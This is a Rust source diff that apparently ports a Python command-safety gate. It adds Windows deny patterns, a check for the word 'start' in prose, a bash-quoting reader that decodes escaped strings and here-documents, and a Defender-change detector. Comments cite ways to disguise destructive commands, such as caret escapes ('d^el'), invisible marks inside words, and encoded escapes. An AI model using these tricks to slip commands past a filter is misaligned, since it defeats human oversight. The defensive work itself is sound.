@@ -9,6 +9,7 @@
 //! stops after a backtrack limit; a search that hits it, or any other engine
 //! error, denies (fails closed).
 
+use std::collections::HashMap;
 use std::sync::OnceLock;
 
 use fancy_regex::{Regex as Fancy, RegexBuilder};
@@ -16,8 +17,10 @@ use regex::{Captures, Regex};
 
 use freefall_pycompat::pattern::{Flags, translate};
 use freefall_pycompat::pyclass::{SPACE, WORD};
+use freefall_pycompat::text::{digit_value, is_space};
 
 use crate::pypatterns;
+use crate::rules::LINE_BREAKS;
 
 /// fancy-regex's backtrack limit per search (its default is 1 million).
 /// Python's re has none. Past the limit the search denies (fails closed).
@@ -63,6 +66,165 @@ fn windows_deny_re() -> &'static Fancy {
     })
 }
 
+fn windows_deny_v1_re() -> &'static Fancy {
+    static RE: OnceLock<Fancy> = OnceLock::new();
+    RE.get_or_init(|| {
+        let flags = Flags {
+            ignore_case: true,
+            multiline: false,
+            verbose: true,
+            dotall: false,
+        };
+        build(&translate(pypatterns::WINDOWS_DENY_TEXT_V1, flags))
+    })
+}
+
+fn windows_anywhere_re() -> &'static Fancy {
+    static RE: OnceLock<Fancy> = OnceLock::new();
+    RE.get_or_init(|| {
+        let flags = Flags {
+            ignore_case: true,
+            multiline: false,
+            verbose: true,
+            dotall: false,
+        };
+        build(&translate(pypatterns::WINDOWS_DENY_TEXT_ANYWHERE, flags))
+    })
+}
+
+/// Python `_NOT_PROSE_BEFORE_START`: words after which start is a command.
+const NOT_PROSE_BEFORE_START: [&str; 18] = [
+    "start",
+    "saps",
+    "start-process",
+    "return",
+    "throw",
+    "exit",
+    "call",
+    "do",
+    "else",
+    "if",
+    "then",
+    "elif",
+    "time",
+    "exec",
+    "nohup",
+    "env",
+    "command",
+    "winpty",
+];
+
+/// Python `str.isalnum()`: `\w` without `_`.
+fn is_alnum(c: char) -> bool {
+    static WORD_RE: OnceLock<Regex> = OnceLock::new();
+    let word = WORD_RE.get_or_init(|| Regex::new(&format!("[{WORD}]")).expect("word class compiles"));
+    c != '_' && word.is_match(c.encode_utf8(&mut [0; 4]))
+}
+
+/// Python `_prose_word_before_start`: it holds a letter (alphanumeric, not
+/// a decimal digit) and, without trailing punctuation, is not a command
+/// keyword.
+fn prose_word_before_start(word: &str) -> bool {
+    let has_letter = word.chars().any(|c| is_alnum(c) && digit_value(c).is_none());
+    has_letter && !NOT_PROSE_BEFORE_START.contains(&word.trim_end_matches(['.', ',', '!', '?', ':', '\'']))
+}
+
+/// Python `prose_start(text)`: start inside a sentence ("Please start rm
+/// work on the branch"), where main's start-anywhere rule denied. Only
+/// letters and digits (any script), whitespace and `. , ! ? ' - : \ /` once
+/// invisible marks are dropped and the long s and Kelvin sign read as s and
+/// k, no word `if`, and every start word on its own: after whitespace (not
+/// glued to a mark, as in `,start`) and after a word that holds a letter and
+/// is not a command keyword.
+pub fn prose_start(text: &str) -> bool {
+    let t = marks_re()
+        .replace_all(text, "")
+        .replace('\u{17f}', "s")
+        .replace('\u{212a}', "k");
+    if !t
+        .chars()
+        .all(|c| is_space(c) || ".,!?'-:\\/".contains(c) || is_alnum(c))
+    {
+        return false;
+    }
+    let low = t.to_lowercase();
+    if low.split(|c: char| !is_alnum(c)).any(|w| w == "if") {
+        return false;
+    }
+    let words: Vec<&str> = low.split(is_space).filter(|w| !w.is_empty()).collect();
+    let mut found = false;
+    for (k, word) in words.iter().enumerate() {
+        for (i, _) in word.match_indices("start") {
+            let before = word[..i].chars().next_back();
+            let after = word[i + 5..].chars().next();
+            if before.is_none_or(|c| !is_alnum(c)) && after.is_none_or(|c| !is_alnum(c)) {
+                found = true;
+                if i > 0 || k == 0 || !prose_word_before_start(words[k - 1]) {
+                    return false;
+                }
+            }
+        }
+    }
+    found
+}
+
+/// Python `_MARKS`: one invisible mark (`_INVISIBLE_MARKS`).
+fn marks_re() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(&format!("[{}]", pypatterns::INVISIBLE_MARKS)).expect("marks class compiles"))
+}
+
+/// Python `_windows_search`: `re` on the raw text and again without cmd.exe's
+/// `^` escapes; then the same without invisible marks, which can sit inside
+/// a word (`c\u{ad}all start diskpart`). An engine error is returned.
+fn windows_search_with(re: &Fancy, text: &str, strip_marks: bool) -> Result<bool, fancy_regex::Error> {
+    let stripped = (strip_marks && marks_re().is_match(text)).then(|| marks_re().replace_all(text, "").into_owned());
+    for t in std::iter::once(text).chain(stripped.as_deref()) {
+        if re.is_match(t)? {
+            return Ok(true);
+        }
+        if t.contains('^') {
+            // Python: _CARET.sub("", _CMD_QUOTE_CARET.sub(r"\1", t)).
+            let unquoted = normalizer().cmd_quote_caret.replace_all(t, "${1}");
+            if re.is_match(&drop_carets(&unquoted))? {
+                return Ok(true);
+            }
+        }
+    }
+    Ok(false)
+}
+
+/// Python `windows_deny_v1(text)`: main's Windows pattern before the
+/// round-two changes (`WINDOWS_DENY_TEXT_V1`), raw and without `^`. Tests
+/// check the gate never denies less except where Python's review allows it.
+pub fn windows_deny_v1(text: &str) -> bool {
+    windows_search_with(windows_deny_v1_re(), text, false).unwrap_or(true)
+}
+
+fn windows_ask_re() -> &'static Fancy {
+    static RE: OnceLock<Fancy> = OnceLock::new();
+    RE.get_or_init(|| {
+        let flags = Flags {
+            ignore_case: true,
+            multiline: false,
+            verbose: false,
+            dotall: false,
+        };
+        build(&translate(pypatterns::WINDOWS_ASK_TEXT, flags))
+    })
+}
+
+/// Python `windows_asks(text)`: a change to Microsoft Defender's protection
+/// that asks on a Windows client (`WINDOWS_ASK_TEXT`), on the raw text and
+/// again without cmd.exe's `^` escapes and invisible marks. An engine error
+/// asks.
+pub fn windows_asks(text: &str) -> bool {
+    windows_search_with(windows_ask_re(), text, true).unwrap_or(true)
+}
+
+/// Python `DEFENDER_REASON`.
+pub const DEFENDER_REASON: &str = "changes Microsoft Defender's protection";
+
 /// `DENY_TEXT.search(text)`: dangerous shell text. Run it on
 /// [`normalize_for_deny`]'s output, as the gate does.
 pub fn deny_text(text: &str) -> bool {
@@ -78,28 +240,18 @@ pub fn deny_search(text: &str) -> Result<bool, fancy_regex::Error> {
 /// The raw searches of [`windows_deny_text`], both passes; an error is the
 /// backtrack limit, which [`windows_deny_text`] turns into a deny.
 pub fn windows_search(text: &str) -> Result<bool, fancy_regex::Error> {
-    let re = windows_deny_re();
-    if re.is_match(text)? || !text.contains('^') {
-        return re.is_match(text);
-    }
-    let unquoted = normalizer().cmd_quote_caret.replace_all(text, "${1}");
-    re.is_match(&drop_carets(&unquoted))
+    Ok(windows_search_with(windows_deny_re(), text, true)?
+        || (windows_search_with(windows_anywhere_re(), text, true)? && !prose_start(text)))
 }
 
 /// `windows_deny(text)`: a Windows shell command, on the raw text
 /// (backslashes are path separators there), and again without cmd.exe's
-/// `^` escapes, which cmd drops (`cmd /c ^del`, `d^el` runs del).
+/// `^` escapes, which cmd drops (`cmd /c ^del`, `d^el` runs del), and
+/// without invisible marks; or main's start-anywhere reading
+/// (`WINDOWS_DENY_TEXT_ANYWHERE`) unless start sits in prose
+/// ([`prose_start`]). An engine error denies.
 pub fn windows_deny_text(text: &str) -> bool {
-    let re = windows_deny_re();
-    if re.is_match(text).unwrap_or(true) {
-        return true;
-    }
-    if !text.contains('^') {
-        return false;
-    }
-    // Python: _CARET.sub("", _CMD_QUOTE_CARET.sub(r"\1", text)).
-    let unquoted = normalizer().cmd_quote_caret.replace_all(text, "${1}");
-    re.is_match(&drop_carets(&unquoted)).unwrap_or(true)
+    windows_search(text).unwrap_or(true)
 }
 
 /// Python `_CARET.sub("", text)` with `_CARET = (?<!["'/])\^`: drop every
@@ -119,10 +271,10 @@ fn drop_carets(text: &str) -> String {
 }
 
 struct Normalizer {
+    ansi_c_v1: Regex,
+    ansi_c_v1_escape: Regex,
     ifs: Regex,
     continuation: Regex,
-    ansi_c: Regex,
-    ansi_c_escape: Regex,
     ansi_c_keep: Regex,
     quoted: Regex,
     cmd_quote_caret: Regex,
@@ -132,13 +284,14 @@ struct Normalizer {
 fn normalizer() -> &'static Normalizer {
     static N: OnceLock<Normalizer> = OnceLock::new();
     N.get_or_init(|| Normalizer {
-        ifs: Regex::new(r"\$\{IFS\}|\$IFS").unwrap(),
-        continuation: Regex::new(r"\\\r?\n").unwrap(),
-        ansi_c: Regex::new(&format!(
+        // Python _ANSI_C_V1 and _ANSI_C_V1_ESCAPE (main's reading before #340).
+        ansi_c_v1: Regex::new(&format!(
             r"\$'((?:[{WORD}./\-]|\\x[0-9a-fA-F]{{1,2}}|\\[0-7]{{1,3}})*)'"
         ))
         .unwrap(),
-        ansi_c_escape: Regex::new(r"\\x([0-9a-fA-F]{1,2})|\\([0-7]{1,3})").unwrap(),
+        ansi_c_v1_escape: Regex::new(r"\\x([0-9a-fA-F]{1,2})|\\([0-7]{1,3})").unwrap(),
+        ifs: Regex::new(r"\$\{IFS\}|\$IFS").unwrap(),
+        continuation: Regex::new(r"\\\r?\n").unwrap(),
         // Python: _ANSI_C_KEEP.fullmatch(ch) with [\w./-].
         ansi_c_keep: Regex::new(&format!(r"\A[{WORD}./\-]\z")).unwrap(),
         // Python: (/[cCkK]\s*+")\^ (cmd /c "^del x": cmd strips the quotes,
@@ -153,6 +306,673 @@ fn normalizer() -> &'static Normalizer {
     })
 }
 
+/// Python `_ansi_c_escape`: the escape at `body[i]` (a backslash) in the
+/// body of a `$'...'`, as its code point or the text bash keeps as written,
+/// and where it ends. Up to 2 hex digits after `\x`, 4 after `\u`, 8 after
+/// `\U`, 3 octal digits (low 8 bits: `\563` is `s`, `\400` is NUL), `\cX` as
+/// `toupper(X) & 0x1F` (`\c\` also takes a second backslash right after
+/// it); `\c` at the end of the body and an unknown escape stay as written.
+enum Escape {
+    Code(u32),
+    Text(String),
+}
+
+fn ansi_c_escape(body: &[char], i: usize) -> (Escape, usize) {
+    let Some(&c) = body.get(i + 1) else {
+        return (Escape::Text("\\".into()), i + 1);
+    };
+    let digits = |from: usize, radix: u32, most: usize| {
+        let mut j = from;
+        while j < body.len() && j - from < most && body[j].is_digit(radix) {
+            j += 1;
+        }
+        j
+    };
+    let simple = match c {
+        'a' => Some(7),
+        'b' => Some(8),
+        'e' | 'E' => Some(27),
+        'f' => Some(12),
+        'n' => Some(10),
+        'r' => Some(13),
+        't' => Some(9),
+        'v' => Some(11),
+        '\\' => Some(92),
+        '\'' => Some(39),
+        '"' => Some(34),
+        '?' => Some(63),
+        _ => None,
+    };
+    if let Some(code) = simple {
+        return (Escape::Code(code), i + 2);
+    }
+    if let Some(most) = match c {
+        'x' => Some(2),
+        'u' => Some(4),
+        'U' => Some(8),
+        _ => None,
+    } {
+        let j = digits(i + 2, 16, most);
+        if j == i + 2 {
+            return (Escape::Text(format!("\\{c}")), i + 2);
+        }
+        let hex: String = body[i + 2..j].iter().collect();
+        return (Escape::Code(u32::from_str_radix(&hex, 16).unwrap_or(u32::MAX)), j);
+    }
+    if c.is_digit(8) {
+        let j = digits(i + 1, 8, 3);
+        let oct: String = body[i + 1..j].iter().collect();
+        return (Escape::Code(u32::from_str_radix(&oct, 8).unwrap_or(0) & 0xFF), j);
+    }
+    if c == 'c' {
+        if let Some(&x) = body.get(i + 2) {
+            // C toupper on the byte: the first UTF-8 byte of a non-ASCII X.
+            let byte = if x.is_ascii() {
+                x.to_ascii_uppercase() as u32
+            } else {
+                x.to_string().as_bytes()[0] as u32
+            };
+            let mut j = i + 3;
+            if x == '\\' && body.get(j) == Some(&'\\') {
+                j += 1;
+            }
+            return (Escape::Code(byte & 0x1F), j);
+        }
+    }
+    (Escape::Text(format!("\\{c}")), i + 2)
+}
+
+/// Python `_ansi_c_char`: a decoded escape is kept only when it is a word
+/// character, ".", "/" or "-", and is "_" otherwise; code 0 is NUL, and bash
+/// drops a `\U` escape at 0x80000000 or above.
+fn ansi_c_char(code: u32, keep: &Regex) -> String {
+    if code == 0 {
+        return "\0".into();
+    }
+    if code >= 0x8000_0000 {
+        return String::new();
+    }
+    match char::from_u32(code).map(String::from) {
+        Some(ch) if keep.is_match(&ch) => ch,
+        _ => "_".into(),
+    }
+}
+
+/// Python `_ansi_c_body`: escapes decoded and, with `cut`, nothing from a
+/// NUL on; without `cut` a NUL reads as "_".
+fn ansi_c_body(body: &[char], cut: bool, keep: &Regex) -> String {
+    let mut out = String::new();
+    let mut i = 0;
+    while i < body.len() {
+        let piece = if body[i] == '\\' {
+            let (value, next) = ansi_c_escape(body, i);
+            i = next;
+            match value {
+                Escape::Code(code) => ansi_c_char(code, keep),
+                Escape::Text(text) => text,
+            }
+        } else {
+            i += 1;
+            body[i - 1].to_string()
+        };
+        if piece == "\0" {
+            if cut {
+                break;
+            }
+            out.push('_');
+        } else {
+            out.push_str(&piece);
+        }
+    }
+    out
+}
+
+/// Python `_WORD_START`: a `#` after one of these begins a comment (bash's
+/// blanks, newline and metacharacters; other whitespace is part of a word).
+fn word_start(c: char) -> bool {
+    matches!(c, ' ' | '\t' | '\n' | ';' | '&' | '|' | '(' | ')' | '<' | '>')
+}
+
+/// Python `ansi_c_strings(text)`: the reading that follows bash's quoting
+/// and cuts at a NUL (see [`ansi_c_reading`]).
+pub fn ansi_c_strings(text: &str) -> String {
+    ansi_c_reading(text, true, true, false)
+}
+
+/// Python `_heredoc_word`: the here-document after `<<` at `t[i]`: its
+/// delimiter, whether any part of it is quoted, whether `<<-` strips leading
+/// tabs, and where the word ends.
+fn heredoc_word(t: &[char], i: usize, limit: usize) -> (Vec<char>, bool, bool, usize) {
+    let strip = i < limit && t[i] == '-';
+    let mut i = i + usize::from(strip);
+    while i < limit && (t[i] == ' ' || t[i] == '\t') {
+        i += 1;
+    }
+    let mut j = i;
+    while j < limit && !is_space(t[j]) && !matches!(t[j], ';' | '&' | '|' | '(' | ')' | '<' | '>') {
+        j += 1;
+    }
+    let word = &t[i..j];
+    let quoted = word.iter().any(|&c| matches!(c, '\'' | '"' | '\\'));
+    let delim = word
+        .iter()
+        .copied()
+        .filter(|&c| !matches!(c, '\'' | '"' | '\\'))
+        .collect();
+    (delim, quoted, strip, j)
+}
+
+/// Python `_line_index`: every line's (start, end) by its text, and by its
+/// text without leading tabs, so finding a delimiter line is a lookup.
+type LineIndex = [HashMap<Vec<char>, Vec<(usize, usize)>>; 2];
+
+fn line_index(t: &[char]) -> LineIndex {
+    let mut index: LineIndex = [HashMap::new(), HashMap::new()];
+    let mut i = 0;
+    loop {
+        let end = t[i..].iter().position(|&c| c == '\n').map_or(t.len(), |k| i + k);
+        let line = &t[i..end];
+        let tabs = line.iter().take_while(|&&c| c == '\t').count();
+        index[0].entry(line.to_vec()).or_default().push((i, end));
+        index[1].entry(line[tabs..].to_vec()).or_default().push((i, end));
+        if end == t.len() {
+            break;
+        }
+        i = end + 1;
+    }
+    index
+}
+
+/// Python `_heredoc_end`: the start and end of the delimiter line of a
+/// here-document body that starts at `t[i]` (both `limit` when none).
+fn heredoc_end(index: &LineIndex, i: usize, limit: usize, delim: &[char], strip: bool) -> (usize, usize) {
+    let found = index[usize::from(strip)].get(delim).map_or(&[][..], Vec::as_slice);
+    let k = found.partition_point(|&(start, _)| start < i);
+    match found.get(k) {
+        Some(&(start, end)) if end <= limit => (start, end),
+        _ => (limit, limit),
+    }
+}
+
+/// Python `_closing_backtick`: the closing `` ` `` of the substitution
+/// opened at `t[i]` (only a backslash escapes one).
+fn closing_backtick(t: &[char], i: usize, limit: usize) -> usize {
+    let mut j = i + 1;
+    while j < limit && t[j] != '`' {
+        j += if t[j] == '\\' { 2 } else { 1 };
+    }
+    j.min(limit)
+}
+
+#[derive(Clone, Copy, PartialEq)]
+enum Kind {
+    Cmd,
+    Ar,
+    Dq,
+    Par,
+    Hd,
+}
+
+/// One context of [`bash_reading`] (Python's list): `closer` is `)` or
+/// `` ` `` for a command substitution; `depth` counts `(` to the closer;
+/// `limit` is where it ends and `after` where the text goes on; `cases`
+/// counts open `case` words; `cmd_pos` is whether a command word may start
+/// here (only there is `case` a reserved word), `esac_pos` whether `esac`
+/// is reserved here, `fname` whether the next word names a function.
+struct Ctx {
+    kind: Kind,
+    closer: char,
+    depth: usize,
+    limit: usize,
+    after: usize,
+    cases: usize,
+    cmd_pos: bool,
+    esac_pos: bool,
+    fname: bool,
+}
+
+fn ctx(kind: Kind, closer: char, limit: usize, after: usize) -> Ctx {
+    Ctx {
+        kind,
+        closer,
+        depth: 0,
+        limit,
+        after,
+        cases: 0,
+        cmd_pos: kind == Kind::Cmd,
+        esac_pos: kind == Kind::Cmd,
+        fname: false,
+    }
+}
+
+/// Python `_LEAD_WORDS`: reserved words a command may follow.
+const LEAD_WORDS: [&str; 12] = [
+    "if", "then", "else", "elif", "while", "until", "do", "time", "-p", "!", "{", "coproc",
+];
+
+/// Python `_END_WORDS`: words after which `esac` is reserved but `case` is not.
+const END_WORDS: [&str; 4] = ["fi", "done", "}", "]]"];
+
+/// Python `_bare_word`: the word at `t[i]` if it is at most 8 characters
+/// long and ends at a blank, a metacharacter or `limit`; empty otherwise.
+fn bare_word(t: &[char], i: usize, limit: usize) -> String {
+    let end = limit.min(i + 9);
+    let mut j = i;
+    while j < end && !word_start(t[j]) {
+        j += 1;
+    }
+    if j < end || j == limit {
+        t[i..j].iter().collect()
+    } else {
+        String::new()
+    }
+}
+
+/// Python `_paren_pairs`: the index of the `)` closing each `(`, as bash
+/// pairs them when it looks for the `))` of `$((` (`'...'` and `$'...'`
+/// skipped, a backslash escaping, inside `"..."` only `$(` opening one);
+/// `usize::MAX` for none. Linear.
+fn paren_pairs(t: &[char]) -> Vec<usize> {
+    let n = t.len();
+    let mut pairs = vec![usize::MAX; n];
+    let mut opened: Vec<(usize, bool)> = Vec::new();
+    let mut in_dq = vec![false];
+    let mut k = 0;
+    while k < n {
+        let ch = t[k];
+        if ch == '\\' {
+            k += 2;
+            continue;
+        }
+        if *in_dq.last().unwrap_or(&false) {
+            if ch == '"' {
+                in_dq.pop();
+            } else if ch == '$' && t.get(k + 1) == Some(&'(') {
+                opened.push((k + 1, true));
+                in_dq.push(false);
+                k += 2;
+                continue;
+            }
+        } else if ch == '\'' {
+            let escapes = k > 0 && t[k - 1] == '$';
+            k += 1;
+            while k < n && t[k] != '\'' {
+                k += if escapes && t[k] == '\\' { 2 } else { 1 };
+            }
+        } else if ch == '"' {
+            in_dq.push(true);
+        } else if ch == '(' {
+            opened.push((k, false));
+        } else if ch == ')' {
+            if let Some((o, left_dq)) = opened.pop() {
+                pairs[o] = k;
+                if left_dq {
+                    in_dq.pop();
+                }
+            }
+        }
+        k += 1;
+    }
+    pairs
+}
+
+/// Python `_arithmetic`: whether the `((` at `t[i]` is arithmetic (its two
+/// `(` close together as `))` before `limit`).
+fn arithmetic(pairs: &[usize], i: usize, limit: usize) -> bool {
+    let inner = pairs.get(i + 1).copied().unwrap_or(usize::MAX);
+    inner != usize::MAX && pairs.get(i).copied() == Some(inner + 1) && inner + 1 < limit
+}
+
+/// Python `_bash_reading`: `$'...'` decoded only where bash decodes it, with
+/// a stack of contexts (linear, no recursion): a command (the text, `$(...)`
+/// or `` `...` ``), arithmetic, `"..."`, `${...}` and a here-document body.
+/// With `legacy`, `case` and `esac` count wherever a word starts and `$((`
+/// and `((` are always arithmetic, as #340 read them.
+fn bash_reading(t: &[char], cut: bool, keep: &Regex, legacy: bool) -> String {
+    let n = t.len();
+    let mut out = String::with_capacity(n);
+    let mut stack = vec![ctx(Kind::Cmd, ' ', n, n)];
+    let mut pending: std::collections::VecDeque<(Vec<char>, bool, bool)> = Default::default();
+    let mut lines: Option<LineIndex> = None;
+    let mut pairs: Option<Vec<usize>> = None;
+    let starts = |i: usize, s: &str| s.chars().enumerate().all(|(k, c)| t.get(i + k) == Some(&c));
+    let mut i = 0;
+    loop {
+        while stack.len() > 1 && i >= stack.last().unwrap().limit {
+            let done = stack.pop().unwrap();
+            if i < done.after {
+                out.extend(&t[i..done.after]);
+                i = done.after;
+            }
+        }
+        if i >= n {
+            break;
+        }
+        let top = stack.len() - 1;
+        let (kind, closer, limit) = (stack[top].kind, stack[top].closer, stack[top].limit);
+        let c = t[i];
+        let (at_cmd, at_esac) = (stack[top].cmd_pos, stack[top].esac_pos);
+        if kind == Kind::Cmd && c != ' ' && c != '\t' {
+            let sep = matches!(c, ';' | '&' | '|' | '(' | ')' | '\n');
+            // ;; ;& ;;& end a case item: a pattern follows.
+            let item_end = stack[top].cases > 0 && matches!(c, ';' | '&') && i > 0 && t[i - 1] == ';';
+            stack[top].cmd_pos = sep && !item_end;
+            stack[top].esac_pos = sep;
+        }
+        if c == '\\' {
+            let j = (i + 2).min(limit);
+            out.extend(&t[i..j]);
+            i = j;
+            continue;
+        }
+        if c == '`' {
+            let close = closing_backtick(t, i, limit);
+            stack.push(ctx(Kind::Cmd, '`', close, (close + 1).min(limit)));
+            out.push(c);
+            i += 1;
+            continue;
+        }
+        if c == '$' && i + 1 < limit {
+            let next = t[i + 1];
+            if next == '$' {
+                out.push_str("$$");
+                i += 2;
+                continue;
+            }
+            if next == '('
+                && starts(i, "$((")
+                && (legacy || arithmetic(pairs.get_or_insert_with(|| paren_pairs(t)), i + 1, limit))
+            {
+                stack.push(ctx(Kind::Ar, ' ', limit, limit));
+                out.push_str("$((");
+                i += 3;
+                continue;
+            }
+            if next == '(' {
+                stack.push(ctx(Kind::Cmd, ')', limit, limit));
+                out.push_str("$(");
+                i += 2;
+                continue;
+            }
+            if next == '{' {
+                stack.push(ctx(Kind::Par, ' ', limit, limit));
+                out.push_str("${");
+                i += 2;
+                continue;
+            }
+            if next == '\'' && matches!(kind, Kind::Cmd | Kind::Ar | Kind::Par) {
+                let mut j = i + 2;
+                while j < limit && t[j] != '\'' {
+                    j += if t[j] == '\\' { 2 } else { 1 };
+                }
+                if j >= limit {
+                    out.extend(&t[i..limit]);
+                    i = limit;
+                    continue;
+                }
+                out.push_str(&ansi_c_body(&t[i + 2..j], cut, keep));
+                i = j + 1;
+                continue;
+            }
+            if next == '"' && matches!(kind, Kind::Cmd | Kind::Par) {
+                i += 1; // the $ of $"..." goes
+                continue;
+            }
+        }
+        let single_quote = |out: &mut String, i: usize| -> usize {
+            let j = t[i + 1..limit]
+                .iter()
+                .position(|&x| x == '\'')
+                .map_or(limit, |k| i + 1 + k + 1);
+            out.extend(&t[i..j]);
+            j
+        };
+        match kind {
+            Kind::Dq => {
+                if c == '"' {
+                    stack.pop();
+                }
+            }
+            Kind::Par => {
+                if c == '}' {
+                    stack.pop(); // bash ends ${...} at the first }
+                } else if c == '"' {
+                    stack.push(ctx(Kind::Dq, ' ', limit, limit));
+                } else if c == '\'' {
+                    // Paired even inside "${...}" (bash 5.2: "${x:-'}'}" is '}').
+                    i = single_quote(&mut out, i);
+                    continue;
+                }
+            }
+            Kind::Ar => {
+                if c == '(' {
+                    stack[top].depth += 1;
+                } else if c == ')' && stack[top].depth > 0 {
+                    stack[top].depth -= 1;
+                } else if c == ')' {
+                    stack.pop();
+                    let end = if starts(i, "))") { i + 2 } else { i + 1 };
+                    out.extend(&t[i..end]);
+                    i = end;
+                    continue;
+                }
+            }
+            Kind::Cmd => {
+                if c == '\'' {
+                    i = single_quote(&mut out, i);
+                    continue;
+                }
+                let word = i == 0 || word_start(t[i - 1]);
+                if word && !legacy && !word_start(c) {
+                    if stack[top].fname {
+                        // The name in `function NAME`: a command follows.
+                        let mut j = i;
+                        while j < limit && !word_start(t[j]) {
+                            j += 1;
+                        }
+                        out.extend(&t[i..j]);
+                        i = j;
+                        (stack[top].cmd_pos, stack[top].esac_pos, stack[top].fname) = (true, true, false);
+                        continue;
+                    }
+                    let w = bare_word(t, i, limit);
+                    let cases = stack[top].cases;
+                    let reserved = if at_cmd && LEAD_WORDS.contains(&w.as_str()) {
+                        Some((true, true, false))
+                    } else if at_cmd && w == "function" {
+                        Some((false, false, true))
+                    } else if (at_cmd && END_WORDS.contains(&w.as_str()))
+                        || w == "]]"
+                        || (w == "in" && cases > 0 && !at_cmd)
+                    {
+                        Some((false, true, false))
+                    } else if at_esac && w == "esac" {
+                        stack[top].cases = cases.saturating_sub(1);
+                        Some((false, true, false))
+                    } else {
+                        None
+                    };
+                    if let Some(r) = reserved {
+                        out.push_str(&w);
+                        i += w.chars().count();
+                        (stack[top].cmd_pos, stack[top].esac_pos, stack[top].fname) = r;
+                        continue;
+                    }
+                }
+                let after4 = t.get(i + 4).copied();
+                let dparen = word && starts(i, "((");
+                if c == '"' {
+                    stack.push(ctx(Kind::Dq, ' ', limit, limit));
+                } else if dparen && (legacy || arithmetic(pairs.get_or_insert_with(|| paren_pairs(t)), i, limit)) {
+                    stack.push(ctx(Kind::Ar, ' ', limit, limit));
+                    out.push_str("((");
+                    i += 2;
+                    continue;
+                } else if c == '(' && closer == ')' {
+                    stack[top].depth += 1;
+                } else if c == ')' && closer == ')' && stack[top].depth > 0 {
+                    stack[top].depth -= 1;
+                } else if c == ')' && closer == ')' && stack[top].cases == 0 {
+                    stack.pop();
+                } else if (if legacy { word } else { at_cmd }) && starts(i, "case") && after4.is_some_and(is_space) {
+                    stack[top].cases += 1;
+                } else if legacy
+                    && word
+                    && starts(i, "esac")
+                    && matches!(after4, None | Some(' ' | '\t' | '\n' | ';' | '&' | '|' | ')'))
+                {
+                    stack[top].cases = stack[top].cases.saturating_sub(1);
+                } else if c == '#' && word {
+                    let mut j = i;
+                    while j < limit && !LINE_BREAKS.contains(&t[j]) {
+                        j += 1;
+                    }
+                    out.extend(&t[i..j]);
+                    i = j;
+                    continue;
+                } else if c == '<' && starts(i, "<<") && !starts(i, "<<<") {
+                    let (delim, quoted, strip, j) = heredoc_word(t, i + 2, limit);
+                    if !delim.is_empty() {
+                        pending.push_back((delim, quoted, strip));
+                    }
+                    out.extend(&t[i..j]);
+                    i = j;
+                    continue;
+                } else if c == '\n' && !pending.is_empty() {
+                    out.push(c);
+                    i += 1;
+                    let (delim, quoted, strip) = pending.pop_front().unwrap();
+                    let index = lines.get_or_insert_with(|| line_index(t));
+                    let (body_end, line_end) = heredoc_end(index, i, limit, &delim, strip);
+                    if quoted {
+                        out.extend(&t[i..line_end]);
+                        i = line_end;
+                    } else {
+                        stack.push(ctx(Kind::Hd, ' ', body_end, line_end));
+                    }
+                    continue;
+                }
+            }
+            Kind::Hd => {}
+        }
+        out.push(c);
+        i += 1;
+    }
+    out
+}
+
+/// Python `ansi_c_strings_v1`: main's `$'...'` reading before #340
+/// (`\xHH` and octal escapes in a body of word characters, `.`, `/` and
+/// `-`, cut at a NUL). [`normalize_for_deny`] checks it with the others, so
+/// the gate is never laxer than that reading.
+pub fn ansi_c_strings_v1(text: &str) -> String {
+    let n = normalizer();
+    n.ansi_c_v1
+        .replace_all(text, |c: &Captures| {
+            let body = n
+                .ansi_c_v1_escape
+                .replace_all(&c[1], |e: &Captures| {
+                    let code = match e.get(1) {
+                        Some(hex) => u32::from_str_radix(hex.as_str(), 16),
+                        None => u32::from_str_radix(&e[2], 8),
+                    };
+                    match code.ok().and_then(char::from_u32).map(String::from) {
+                        Some(ch) if ch == "\0" || n.ansi_c_keep.is_match(&ch) => ch,
+                        _ => "_".to_string(),
+                    }
+                })
+                .into_owned();
+            match body.find('\0') {
+                Some(i) => body[..i].to_string(),
+                None => body,
+            }
+        })
+        .into_owned()
+}
+
+/// Python `ansi_c_spells_command`: whether a `$'...'` anywhere in the text
+/// (also inside quotes) has a `\x`, `\u`, `\U` or octal escape that decodes
+/// to an ASCII letter or digit. Linear: the quote of the next `$'` always
+/// ends the body before it.
+pub fn ansi_c_spells_command(text: &str) -> bool {
+    let t: Vec<char> = text.chars().collect();
+    let n = t.len();
+    let find = |from: usize| (from..n.saturating_sub(1)).find(|&k| t[k] == '$' && t[k + 1] == '\'');
+    let mut at = find(0);
+    while let Some(i) = at {
+        let mut j = i + 2;
+        while j < n && t[j] != '\'' {
+            if t[j] != '\\' {
+                j += 1;
+                continue;
+            }
+            if matches!(t.get(j + 1), Some('x' | 'u' | 'U' | '0'..='7')) {
+                let (value, next) = ansi_c_escape(&t, j);
+                if let Escape::Code(code) = value {
+                    if code < 0x80 && char::from_u32(code).is_some_and(|c| c.is_ascii_alphanumeric()) {
+                        return true;
+                    }
+                }
+                j = next;
+            } else {
+                j += 2;
+            }
+        }
+        at = find(j.saturating_sub(1).max(i + 2));
+    }
+    false
+}
+
+/// Python `ansi_c_strings(text, quotes, cut)`: every `$'...'` replaced with
+/// what bash puts in the word, `$"..."` read like `"..."`, and a `$'` with
+/// no closing quote leaves the rest as written. A body ends at the first `'`
+/// that no backslash escapes. With `quotes`, only where bash decodes one
+/// ([`bash_reading`]); without, every `$'` starts one. With `cut`, a NUL
+/// drops the rest of its string. Linear.
+pub fn ansi_c_reading(text: &str, quotes: bool, cut: bool, legacy: bool) -> String {
+    let keep = &normalizer().ansi_c_keep;
+    let t: Vec<char> = text.chars().collect();
+    if quotes {
+        return bash_reading(&t, cut, keep, legacy);
+    }
+    let n = t.len();
+    let mut out = String::with_capacity(text.len());
+    let mut i = 0;
+    while i < n {
+        let c = t[i];
+        let next = if c == '$' { t.get(i + 1).copied() } else { None };
+        if next == Some('"') {
+            i += 1; // the $ of $"..." goes
+            continue;
+        }
+        if next != Some('\'') {
+            out.push(c);
+            i += 1;
+            continue;
+        }
+        let mut j = i + 2;
+        while j < n && t[j] != '\'' {
+            j += if t[j] == '\\' { 2 } else { 1 };
+        }
+        if j >= n {
+            out.extend(&t[i..]);
+            break;
+        }
+        out.push_str(&ansi_c_body(&t[i + 2..j], cut, keep));
+        i = j + 1;
+    }
+    out
+}
+
+/// Python `ESCAPED_REASON`: text_rules asks before text with such an escape
+/// ([`ansi_c_spells_command`]).
